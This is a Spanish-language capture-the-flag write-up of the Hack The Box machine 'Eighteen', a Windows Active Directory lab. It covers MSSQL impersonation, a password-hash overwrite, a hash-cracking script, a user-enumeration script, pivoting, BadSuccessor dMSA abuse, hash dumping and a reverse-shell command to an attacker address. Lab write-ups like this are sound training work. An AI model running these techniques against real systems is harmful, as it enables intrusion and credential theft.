@@ -1,0 +1,396 @@
+<!doctype html>
+<html lang="es">
+<head><base href="../../">
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Eighteen - n30xsec</title>
+<link rel="icon" type="image/svg+xml" href="assets/icons/n30xsec.svg?v=2">
+<meta name="robots" content="noindex">
+<meta name="description" content="Eighteen, una máquina easy de Hack The Box con Active Directory, SMB, WinRM.">
+<script src="js/theme.js"></script>
+<link rel="stylesheet" href="css/journal.css">
+<script type="module" src="js/journal.js"></script>
+</head>
+<body data-page="writeup">
+  <article class="report" lang="es" data-original-language="es">
+    <a class="back" href="writeups/">Writeups</a>
+    <div class="writeup-header">
+          <div class="writeup-title-container">
+            <div>
+              <h1 class="writeup-title">Eighteen</h1>
+
+              <div class="writeup-meta">
+                <div class="meta-item">
+                  <svg viewBox="0 0 24 24">
+                    <rect
+                      x="3"
+                      y="4"
+                      width="18"
+                      height="18"
+                      rx="2"
+                      ry="2"
+                    ></rect>
+                    <line x1="16" y1="2" x2="16" y2="6"></line>
+                    <line x1="8" y1="2" x2="8" y2="6"></line>
+                    <line x1="3" y1="10" x2="21" y2="10"></line>
+                  </svg>
+                  <time datetime="2025-12-03">3 de diciembre de 2025</time>
+                </div>
+
+                <div class="meta-item">
+                  <svg viewBox="0 0 24 24">
+                    <circle cx="12" cy="12" r="10"></circle>
+                    <polyline points="12 6 12 12 16 14"></polyline>
+                  </svg>
+                  <span>28 min de lectura</span>
+                </div>
+
+                <div class="meta-item">
+                  <span class="difficulty easy">Easy</span>
+                </div>
+
+                <div class="meta-item">
+                  <img src="assets/icons/htb-icon.svg" alt="Hack The Box" />
+                  <span>Hack The Box</span>
+                </div>
+              </div>
+
+              <div class="writeup-tags">
+                <span class="writeup-tag">Windows</span>
+                <span class="writeup-tag">Active Directory</span>
+                <span class="writeup-tag">SMB</span>
+                <span class="writeup-tag">WinRM</span>
+                <span class="writeup-tag">SQL</span>
+                <span class="writeup-tag">Pivoting</span>
+              </div>
+            </div>
+
+            <img
+              src="assets/images/writeups/eighteen/eighteen.png"
+              alt="Eighteen"
+              class="machine-logo"
+            />
+          </div>
+        </div>
+
+        <!-- Contenido del Write-up -->
+        <div class="writeup-content">
+          <p>---</p>
+          <p>--- --------------</p>
+          <p>As is common in real life Windows penetration tests, you will start the Eighteen box with credentials for the following account: kevin / iNa2we6haRj2gaw!</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/eighteen/01.png" alt="Starting Nmap 7.94SVN ( https://nmap.org ) at 2025-12-03 22:56 EST" width="1140" height="599" loading="lazy" decoding="async"></figure>
+          <p>Tenemos un dominio</p>
+          <p>Un MSSQL y un WinRM</p>
+          <p>Veamos si podemos conectarnos a WinRM con las credenciales que nos dieron</p>
+          <p>No podemos, veamos si podemos conectarnos al MSSQL</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/eighteen/02.png" alt="* ENVCHANGE(DATABASE): 0ld Value: master, New Value: master" width="757" height="376" loading="lazy" decoding="async"></figure>
+          <p>Y sí podemos</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/eighteen/03.png" alt="SQL SELECT name FROM master.dbo.sysdatabases" width="851" height="369" loading="lazy" decoding="async"></figure>
+          <p>Hay una base de datos "financial_planner"</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/eighteen/04.png" alt="-1 ERROR(DCO1): Line 1: The server principal kevin is not able to access the database " width="1522" height="172" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/eighteen/05.png" alt="-1 ERROR(DCO1): Line 105: User does not have permission to perform this action." width="920" height="135" loading="lazy" decoding="async"></figure>
+          <p>Tampoco podemos</p>
+          <p>Veamos si nos pedimos algo a nuestra máquina para ver como quién obtenemos el hash</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/eighteen/06.png" alt="- ERROR(DCO1): Line 105: User does not have permission to perform this action." width="1897" height="872" loading="lazy" decoding="async"></figure>
+          <p>El hash de mssqlsvc</p>
+          <p>Veamos si podemos crackearlo</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/eighteen/07.png" alt="OpenCL API (OpenCL 3.@ PoCL 3.1+debian Linux, None+Asserts, RELOC, S" width="712" height="89" loading="lazy" decoding="async"></figure>
+          <p>No pudimos</p>
+          <p>Veamos si como kevin podemos impersonar otro usuario en la base de datos</p>
+          <pre data-language="SQL"><code>SELECT distinct b.name FROM sys.server_permissions a INNER JOIN sys.server_principals b ON a.grantor_principal_id = b.principal_id WHERE a.permission_name = 'IMPERSONATE'</code></pre>
+          <figure class="writeup-image"><img src="assets/images/writeups/eighteen/08.png" alt="SQL SELECT distinct b.name FROM sys.server_permissions a INNER JOIN sys.server_principals" width="1849" height="176" loading="lazy" decoding="async"></figure>
+          <p>Podemos impersonar a "appdev"</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/eighteen/09.png" alt="SQL EXECUTE AS LOGIN = ‘appdev’" width="395" height="90" loading="lazy" decoding="async"></figure>
+          <p>Veamos si podemos conectarnos a financial_planner</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/eighteen/10.png" alt="* ENVCHANGE(DATABASE): Old Value: master, New Value: financial_planner" width="799" height="141" loading="lazy" decoding="async"></figure>
+          <p>Veamos qué tiene</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/eighteen/11.png" alt="SQL SELECT table_name FROM financial_planner.INFORMATION SCHEMA.TABLES" width="789" height="399" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/eighteen/12.png" alt=".htb pbkdf2:sha256:600000$AMtzteQIG7yAbZIa$0673ad90a0bdafb19d662336f0fce3a9edddb7b19193717" width="1893" height="444" loading="lazy" decoding="async"></figure>
+          <p>Hay un usuario admin y una contraseña</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/eighteen/13.png" alt="@ &amp;=/home/lordvortex/Academy/HTB/maquina/content  &amp; D v" width="876" height="187" loading="lazy" decoding="async"></figure>
+          <p>Podemos tratar de ver</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/eighteen/14.png" alt="\10000 \ Django (PBKDF2-SHA256) pbkde &lt;redacted&gt;" width="1510" height="38" loading="lazy" decoding="async"></figure>
+          <p>Pareciera que debemos ponerlo en ese formato</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/eighteen/15.png" alt="/20300 Python passlib pbkdf2-sha256  $pbkdf2-sha256$29000$x9h7j/Ge8x6DMEao1VqrdQ$kra3R 1w" width="1492" height="38" loading="lazy" decoding="async"></figure>
+          <p>O en este</p>
+          <p>Ok, hashcat no nos lo reconoce, pero es porque debemos transformarlo</p>
+          <p>El modo es el 10900, y así debe estar el hash</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/eighteen/16.png" alt="hashcat (v6.2.6) starting in hash-info mode" width="924" height="673" loading="lazy" decoding="async"></figure>
+          <p>Todas las partes del hash deben estar en base64</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/eighteen/17.png" alt="&lt;redacted&gt;" width="677" height="51" loading="lazy" decoding="async"></figure>
+          <p>Esa parte de nuestro hash está en hexadecimal, por lo que debemos re-encodearlo</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/eighteen/18.png" alt="» echo -n '&lt;redacted&gt;  xxd -r -p " width="1137" height="241" loading="lazy" decoding="async"></figure>
+          <p>Vamos a guardar el nuevo hash</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/eighteen/19.png" alt="&lt;redacted&gt;" width="1189" height="177" loading="lazy" decoding="async"></figure>
+          <p>Si vemos</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/eighteen/20.png" alt="1 Mozilla/5.0 (X11; Linux x86_64; rv:128.0) Gecko/20100101 Firefox/128.0" width="1261" height="329" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/eighteen/21.png" alt="3163 Mozilla/5.0 (X11; Linux x86_64; rv:140.0) Gecko/20100101 Firefox/140.0" width="1160" height="158" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/eighteen/22.png" alt="x86_64; rv:140.0) Gecko/20100101 Firefox/140.0" width="705" height="81" loading="lazy" decoding="async"></figure>
+          <p>Vemos esas rutas</p>
+          <p>Debemos poder desencriptar la contraseña de admin</p>
+          <p>Pero, si tenemos acceso a la base de datos, no podemos simplemente cambiársela?</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/eighteen/23.png" alt="SQL update users set password_hash='hey' where id=1002" width="1918" height="491" loading="lazy" decoding="async"></figure>
+          <p>Podemos, pero para que el servidor lo lea bien necesitamos encriptarlo en el formato que es</p>
+          <p>Tenemos el siguiente script</p>
+          <pre data-language="python"><code>from werkzeug.security import generate_password_hash
+
+h = generate_password_hash("NewPassword123!", method="pbkdf2:sha256", salt_length=16)
+print(h)</code></pre>
+          <figure class="writeup-image"><img src="assets/images/writeups/eighteen/24.png" alt="pbkdf2:sha256:260000$kXN2ccmco1zXAAdQ$53f5f799d0c197103117a605dd611970c748ccbd5a28ebc9ca13" width="1081" height="118" loading="lazy" decoding="async"></figure>
+          <p>No estamos seguro si nos dará problemas por ser un número distinto de iteraciones pero vamos a tratar</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/eighteen/25.png" alt="SQL update users set password_hash='pbkdf2:sha256:260000$kXN2ccmco1zXAAdQ$535F799d0c19710" width="1919" height="395" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/eighteen/26.png" alt="Welcome back, admin!" width="1640" height="984" loading="lazy" decoding="async"></figure>
+          <p>No nos dió problemas</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/eighteen/27.png" alt="Top Expense Categories Recent User Registrations" width="1409" height="548" loading="lazy" decoding="async"></figure>
+          <p>Curioso</p>
+          <p>Usando Flask Y si tratamos con SSTI?</p>
+          <p>No funcionó</p>
+          <p>Bueno, seguimos con lo de la contraseña</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/eighteen/28.png" alt="@) = /home/lordvor tex/Academy/HTB/maguina/content » &amp; » v  hashcat -m 10900 -a 0@ hash ad" width="1554" height="218" loading="lazy" decoding="async"></figure>
+          <p>Podemos tratar de crackearla usando el siguiente script</p>
+          <pre data-language="python"><code>#!/usr/bin/env python3
+import hashlib
+from multiprocessing import Pool
+import sys
+import os
+
+SALT = "AMtzteQIG7yAbZIa"
+ITER = 600000
+HASH = "&lt;redacted&gt;"
+LISTA = "/usr/share/wordlists/rockyou.txt"
+
+def prueba(pwd):
+    try:
+        calc = hashlib.pbkdf2_hmac('sha256', pwd, SALT.encode(), ITER)
+        if calc.hex() == HASH:
+            return pwd.decode('latin-1')
+    except:
+        pass
+    return None
+
+if __name__ == "__main__":
+    print("Empezando fuerza bruta\n")
+    
+    try:
+        with open(LISTA, "rb") as f:
+            claves = []
+            cont = 0
+            
+            for linea in f:
+                clave = linea.strip()
+                if not clave:
+                    continue
+                    
+                claves.append(clave)
+                cont += 1
+                
+                sys.stdout.write(f"\rProbando: {clave.decode('latin-1', 'ignore')[:40]:&lt;40} | Total: {cont}")
+                sys.stdout.flush()
+                
+                if len(claves) &gt;= 2000:
+                    with Pool() as p:
+                        for res in p.imap_unordered(prueba, claves, chunksize=100):
+                            if res:
+                                print(f"\n\n[+] ENCONTRADA: {res}")
+                                p.terminate()
+                                sys.exit(0)
+                    claves = []
+            
+            if claves:
+                with Pool() as p:
+                    for res in p.imap_unordered(prueba, claves, chunksize=100):
+                        if res:
+                            print(f"\n\n[+] ENCONTRADA: {res}")
+                            p.terminate()
+                            sys.exit(0)
+                            
+        print("\n\n[-] No encontrada")
+        
+    except FileNotFoundError:
+        print(f"\n[-] No existe: {LISTA}")
+    except KeyboardInterrupt:
+        print(f"\n\n[-] Detenido | Probadas: {cont}")</code></pre>
+          <figure class="writeup-image"><img src="assets/images/writeups/eighteen/29.png" alt="@) &amp;=/home/lordvortex/Academy/HTB/maquina/content  &amp; ) took E35s D v" width="827" height="222" loading="lazy" decoding="async"></figure>
+          <p>Y pues era iloveyou1</p>
+          <p>Entonces, tenemos una contraseña pero no creo que haya un usuario admin en la máquina</p>
+          <p>Vamos a enumerar usuarios</p>
+          <p>En la base de datos</p>
+          <pre data-language="SQL"><code>SELECT sp.name AS LoginName, sp.type_desc AS LoginType, sp.is_disabled, sl.is_policy_checked, sl.is_expiration_checked, sp.create_date, sp.modify_date FROM sys.server_principals sp LEFT JOIN sys.sql_logins sl ON sp.principal_id = sl.principal_id WHERE sp.type IN ('S', 'U', 'G') ORDER BY sp.name;</code></pre>
+          <figure class="writeup-image"><img src="assets/images/writeups/eighteen/30.png" alt="SQL SELECT sp.name AS LoginName, sp.type_desc AS LoginType, sp.is_disabled, sl.is_policy " width="1919" height="434" loading="lazy" decoding="async"></figure>
+          <p>Veamos si funciona con el ususario "sa"</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/eighteen/31.png" alt="@ &amp;=/home/lordvortex/Academy/HTB/maquina/content  &amp; D took E4ds D v" width="812" height="216" loading="lazy" decoding="async"></figure>
+          <p>Vamos a enumerar usuarios del dominio a través del MSSQL</p>
+          <p>Si nosotros hacemos</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/eighteen/32.png" alt="b'010500000000000515000000d &lt;redacted&gt;" width="1783" height="239" loading="lazy" decoding="async"></figure>
+          <p>Tenemos el SID en hexadecimal</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/eighteen/33.png" alt=" echo -n '&lt;redacted&gt;'  wc -c" width="904" height="189" loading="lazy" decoding="async"></figure>
+          <p>Entonces, los primeros 48 corresponden al SID y los últimos 8 al RID del usuario Entonces, si nosotros hacemos lo siguiente</p>
+          <p>Esto es parecido a lo que hacemos cuando bruteforceamos nombres de usuarios por RPC</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/eighteen/34.png" alt=" f4 01 00 00" width="221" height="45" loading="lazy" decoding="async"></figure>
+          <p>Los ceros podemos omitirlos y los otros pares debemos voltearlos</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/eighteen/35.png" alt=" 0x01f4" width="222" height="101" loading="lazy" decoding="async"></figure>
+          <p>Entonces, vemos que el RID es el 500</p>
+          <p>Y si ponemos 501?</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/eighteen/36.png" alt=" hex(501)" width="192" height="144" loading="lazy" decoding="async"></figure>
+          <p>Ese es el RID</p>
+          <p>Vamos a agregarlo al SID</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/eighteen/37.png" alt=" echo -n '&lt;redacted&gt;  we -c" width="803" height="87" loading="lazy" decoding="async"></figure>
+          <p>Así sería</p>
+          <p>Ahora, para saber a qué usuario pertenece, podemos usar la función SUSER_SNAME()</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/eighteen/38.png" alt="SQL SELECT SUSER_SNAME(0x010500000000000515000000dfdeac44d4131d236f599b765010000)" width="910" height="288" loading="lazy" decoding="async"></figure>
+          <p>Entonces, este es del usuario Guest</p>
+          <p>Entonces, podemos crearnos un script en python para enumerar usuarios en el sistema</p>
+          <p>Vamos a usar pymssql</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/eighteen/39.png" alt="Downloading pymssql-2.3.10-cp311-cp311-manylinux2014_x86_64.manylinux_2_17_x86_64.whl (2.8" width="1058" height="204" loading="lazy" decoding="async"></figure>
+          <p>Entonces, nosotros como sabemos que existe un usuario "mssqlsvc" podemos tratar de ver su RID para tener una idea desde qué valor empiezan los usuarios</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/eighteen/40.png" alt="Python 3.11.2 (main, Mar 13 2023, 12:18:29) GCC 12.2.0 on linux" width="1772" height="387" loading="lazy" decoding="async"></figure>
+          <p>desde el 1601, posiblemente</p>
+          <p>Así nos queda el script</p>
+          <pre data-language="python"><code>import os
+import pymssql
+import signal
+import sys
+import time
+
+# Ctrl + c to stop the script
+def ctrl_c(sig, frame):
+    print("\n[!] Saliendo...")
+    sys.exit(0)
+
+signal.signal(signal.SIGINT, ctrl_c)
+
+
+# Globals variables
+USER = 'kevin'
+PASSWORD = 'iNa2we6haRj2gaw!'
+SERVER = '10.10.11.95'
+
+SID = '0x010500000000000515000000dfdeac44d4131d236f599b76'
+
+def main_script():
+
+    # Establlishing the connection
+    conn = pymssql.connect(server=SERVER, user=USER, password=PASSWORD)
+
+    cursor = conn.cursor()
+    
+    for n in range(1500, 2000):
+
+        i = hex(n).replace('x', '')
+
+        rid = i[2] + i[3] + i[0] + i[1] + '0000'
+        
+
+        cursor.execute(f'SELECT SUSER_SNAME({SID + rid})')
+
+        for row in cursor:
+            
+            if row[0]:
+                print(f'RID -&gt; {n}   -   User -&gt; {row[0]}')
+        
+    
+
+if __name__ == "__main__":
+    main_script()</code></pre>
+          <figure class="writeup-image"><img src="assets/images/writeups/eighteen/41.png" alt="RID - 1602 - User - EIGHTEEN\SQLServer2005SQLBrowserUser$DCO1" width="912" height="353" loading="lazy" decoding="async"></figure>
+          <p>Ahora, con estos usuarios podemos realizar un password spraying contra el winrm</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/eighteen/42.png" alt="WINRM 10.10.11.95 5985 DCOL * 10.0 Build 26100 (name:DCO1) (domain:eighteen.htb)" width="1151" height="237" loading="lazy" decoding="async"></figure>
+          <p>Tenemos credenciales que nos sirven para WinRM</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/eighteen/43.png" alt="Data: For more information, check Evil-WinRM GitHub: https://github.com/Hackplayer:" width="865" height="350" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/eighteen/44.png" alt="RN N N N N NN RN NN RN RN R R" width="891" height="686" loading="lazy" decoding="async"></figure>
+          <p>Hay un kerberos, smb y de todo</p>
+          <p>Vamos a subir sharphound para usar bloodhound</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/eighteen/45.png" alt="ADAM.SCOTT@EIGHTEEN.HTB" width="429" height="130" loading="lazy" decoding="async"></figure>
+          <p>Adam es parte del grupo IT</p>
+          <p>El hecho de que existan estos grupos</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/eighteen/46.png" alt="User - EIGHTEEN\Finance" width="353" height="88" loading="lazy" decoding="async"></figure>
+          <p>Me hace pensar que hay compartidos, por lo que vamos a traernos los puertos de la máquina</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/eighteen/47.png" alt="*Evil-WinRM* PS C:\Themp ./chisel.exe client 10.10.15.2:1234 R:445:127.0.0.1:445 R:139:12" width="1288" height="686" loading="lazy" decoding="async"></figure>
+          <p>Vamos a ver si hay algo en el SMB</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/eighteen/48.png" alt="SMB 127.0.0.1 445 DCo1 * Windows 10.0 Build 26100 x64 (name:DCO1) (domain:eighteen.htb) " width="1541" height="284" loading="lazy" decoding="async"></figure>
+          <p>No parece haber nada interesante realmente</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/eighteen/49.png" alt="E If enabled, a driver is needed to read LSASS memory (If Secure Boot or UEFI, RunAsPPL ca" width="1914" height="645" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/eighteen/50.png" alt="LanmanCompatibilityLevel : (Send NTLMv2 response only - Win7+ default)" width="826" height="471" loading="lazy" decoding="async"></figure>
+          <p>Ok, si vemos el build del SO</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/eighteen/51.png" alt="*Evil-WinRM* PS C:\Temp Get-ItemProperty 'HKLM:\SOFTWARE\Microsoft\Windows NT\CurrentVers" width="1355" height="855" loading="lazy" decoding="async"></figure>
+          <p>Es un 2025 build 26100, veamos si hay CVE's para este build</p>
+          <p>Encontramos una reciente llamada BadSucessor</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/eighteen/52.png" alt="introduced in Windows Server 2025, works with the default configuration, and is trivial" width="970" height="151" loading="lazy" decoding="async"></figure>
+          <p>Entonces, vamos a tratar de explotarlo manualmente</p>
+          <p>Según la guía, necesitamos comprobar que tengamos Create-Child sobre un OU</p>
+          <p>Para enumerar eso vamos a usar PowerView</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/eighteen/53.png" alt="*Evil-WinRM* PS C:\Themp Find-InterestingDomainACL" width="681" height="99" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/eighteen/54.png" alt="ActiveDirectoryRights" width="806" height="304" loading="lazy" decoding="async"></figure>
+          <p>Como somos IT, tenemos CreateChild sobre el OU Staff</p>
+          <pre data-language=""><code>OU=Staff,DC=eighteen,DC=htb</code></pre>
+          <p>Sigamos</p>
+          <p>Debemos crear el dMSA</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/eighteen/55.png" alt="*Evil-WinRM* PS C:\Themp New-ADServiceAccount -Name attacker_dmsa -DNSHostName attacke" width="1905" height="148" loading="lazy" decoding="async"></figure>
+          <p>Ok, para explotar esto vamos a usar la rama dev de powerview.py que viene con una implementación para BadSucessor</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/eighteen/56.png" alt="remotes/origin/HEAD - origin/main" width="862" height="274" loading="lazy" decoding="async"></figure>
+          <p>Una cosa, debemos traernos los puertos de ldap, smb, kerberos, etc.</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/eighteen/57.png" alt="*Evil-WinRM* PS C:\Themp ./chisel.exe client 10.10.15.2:1234 R:389:127.0.0.1:389 R:636:12" width="1910" height="746" loading="lazy" decoding="async"></figure>
+          <p>Ahora sí</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/eighteen/58.png" alt="Logging directory is set to /root/.powerview/logs/eighteen-adam.scott-127.0.0.1" width="901" height="175" loading="lazy" decoding="async"></figure>
+          <p>Vamos a crear el dmsa</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/eighteen/59.png" alt=") Add-DomainDMSA -Identity fake_dmsa -PrincipalsAllowedToRetrieveManagedPassword adam.scot" width="1709" height="301" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/eighteen/60.png" alt=" LDAP-DCO1.eighteen. htb- EIGHTEEN\adam. scott-NS:127.0.0.1" width="1046" height="250" loading="lazy" decoding="async"></figure>
+          <p>Tenemos creado la cuenta del dMSA</p>
+          <p>Lo que sigue es pedir un TGT para el usuario adam.scott que usaremos para pedir un TGS como la cuenta del dMSA que ahora precede al Administrador</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/eighteen/61.png" alt="default_realm = EIGHTEEN.HTB" width="667" height="391" loading="lazy" decoding="async"></figure>
+          <p>Configuramos como 127.0.0.1 porque tenemos los puertos en nuestra máquina</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/eighteen/62.png" alt="Warning: Your password will expire in less than one hour on Mon 13 Sep 2100 10:48:05 PM ED" width="1029" height="302" loading="lazy" decoding="async"></figure>
+          <p>Tenemos el ticket</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/eighteen/63.png" alt=" export KRB5CCNAME=/tmp/krb5cc_0" width="400" height="50" loading="lazy" decoding="async"></figure>
+          <p>Vamos a pedir el TGS impersonando a fake_dmsa</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/eighteen/64.png" alt=" python3 getST.py -impersonate 'fake_dmsa$' -dmsa -self -k -no-pass eighteen.htb/adam.sco" width="1135" height="64" loading="lazy" decoding="async"></figure>
+          <p>Este sería el comando</p>
+          <p>Desde linux nos está dando problemas con respecto a la zona horaria y la diferencia de hora que hay en DC y mi máquina atacante por lo que vamos a realizarlo usando rubeus</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/eighteen/65.png" alt="*Evil-WinRM* PS C:\THemp ./Rubeus.exe asktgt /user:adam.scott /password:iloveyoul /domain" width="1874" height="647" loading="lazy" decoding="async"></figure>
+          <p>Ahora debemos pedir el TGS</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/eighteen/66.png" alt="*Evil-WinRM* PS C:\Temp ./Rubeus.exe asktgs /targetuser:fake_dmsa$ /dmsa /opsec /nowrap /" width="1482" height="284" loading="lazy" decoding="async"></figure>
+          <p>Nos da problemas, vamos a intentar realizarlo con el siguiente script</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/eighteen/67.png" alt="23 J Herramientas  Clases J Cursos  Bugbounty J elPTv2 J OSINT  Vulnerabilites J" width="1428" height="374" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/eighteen/68.png" alt="*Evil-WinRM* PS C:\Temp Import-Module .\BadSuccessor.psi" width="763" height="124" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/eighteen/69.png" alt="*Evil-WinRM* PS C:\Temp BadSuccessor -mode exploit -Path OU=Staff,DC=eighteen,DC=htb -N" width="1919" height="261" loading="lazy" decoding="async"></figure>
+          <p>Podemos pedir los tickets</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/eighteen/70.png" alt="*Evil-WinRM* PS C:\Temp .\Rubeus.exe asktgt /nowrap /user:adam.scott /password:iloveyoul " width="1812" height="467" loading="lazy" decoding="async"></figure>
+          <p>Entonces, solo para descartar que lo que pasa cuando tratamos desde nuestra máquina Linux es por culpa del chisel, vamos a usar ligolo</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/eighteen/71.png" alt=") sudo ip route add 240.0.0.2/32 dev ligolo" width="518" height="144" loading="lazy" decoding="async"></figure>
+          <p>Como son puertos locales debemos usar ese CIDR</p>
+          <p>Establecemos el proxy en nuestra máquina</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/eighteen/72.png" alt="agent.exe : time=2025-12-057T21:18:45-08:00 level=warning msg=warning, certificate vali" width="1552" height="940" loading="lazy" decoding="async"></figure>
+          <p>Tenemos el túnel</p>
+          <p>Vamos a ver si podemos acceder a los puertos locales</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/eighteen/73.png" alt="Starting Nmap 7.94SVN ( https://nmap.org ) at 2025-12-05 17:20 EST" width="763" height="276" loading="lazy" decoding="async"></figure>
+          <p>Podemos acceder</p>
+          <p>Ahora, vamos a tratar de hacer todo de nuevo apuntando a esta dirección</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/eighteen/74.png" alt=") Add-DomainDMSA -Identity fake_dmsa -PrincipalsAllowedToRetrieveManagedPassword adam.scot" width="1678" height="383" loading="lazy" decoding="async"></figure>
+          <p>Modificamos el krb5.conf</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/eighteen/75.png" alt="default_realm = EIGHTEEN.HTB:" width="477" height="290" loading="lazy" decoding="async"></figure>
+          <p>Pedimos el ticket</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/eighteen/76.png" alt="Warning: Your password will expire in less than one hour on Mon 13 Sep 2100 10:48:05 PM ED" width="979" height="137" loading="lazy" decoding="async"></figure>
+          <p>Nos volvió a pedir lo de actualizar el reloj</p>
+          <p>Lo actualizamos con ntpdate, y ahora sí funcionó</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/eighteen/77.png" alt=" python3 getST.py -impersonate 'fake_dmsa$' -dmsa -self -k -no-pass eighteen.htb/adam.sco" width="1208" height="335" loading="lazy" decoding="async"></figure>
+          <p>Tenemos el ticket</p>
+          <p>Ahora, podemos usar este ticket para con secretsdump tener los hashes</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/eighteen/78.png" alt="» mv fake dmsa\$ekrbtgt EIGHTEEN.HTB@EIGHTEEN.HTB.ccache fake_mdsa.ccache" width="809" height="94" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/eighteen/79.png" alt="Impacket v0.14.0.dev0+20251204.163933.2347bd3f - Copyright Fortra, LLC and its affiliated " width="1172" height="780" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/eighteen/80.png" alt="Warning: Remote path completions is disabled due to ruby limitation: quoting_detection_pro" width="1382" height="426" loading="lazy" decoding="async"></figure>
+          <p>Otra cosa que podríamos hacer</p>
+          <p>Como ya tenemos el ticket, también podemos convertirlo a kirbi y cargarlo en la memoria</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/eighteen/81.png" alt="Impacket v0.14.0.dev0+20251204.163933.2347bd3f - Copyright Fortra, LLC and its affiliated " width="1177" height="213" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/eighteen/82.png" alt="Info: Uploading /home/lordvortex/Academy/HTB/maquina/content/fake_dmsa.kirbi to C:\Temp\fa" width="1111" height="363" loading="lazy" decoding="async"></figure>
+          <p>Ahora, con rubeus podemos hacer un pass the ticket</p>
+          <p>Ahora, como WinRM no establece sesiones interactivas que nos permitan realizar pass the ticket, debemos mandarnos una reverse shell con RunasCS</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/eighteen/83.png" alt="*Evil-WinRM* PS C:\Temp .\RunasCs.exe adam.scott iloveyoul cmd.exe -r 10.10.14.107:443 --" width="1379" height="424" loading="lazy" decoding="async"></figure>
+          <p>Entonces, aquí vamos a tratar de crear una sesión con PSCredential</p>
+          <pre data-language="powershell"><code>powershell -c "$cred = New-Object System.Management.Automation.PSCredential('EIGHTEEN\adam.scott', (ConvertTo-SecureString 'iloveyou1' -AsPlainText -Force)); New-PSSession -ComputerName localhost -Credential $cred; Enter-PSSession -Name WinRM1"</code></pre>
+          <p>Importamos el ticket</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/eighteen/84.png" alt="C:\Temp.\Rubeus.exe ptt /ticket:fake_dmsa.kirbi" width="643" height="391" loading="lazy" decoding="async"></figure>
+          <p>Y ya podríamos acceder a los compartidos en C$</p>
+        </div>
+  </article>
+</body>
+</html>
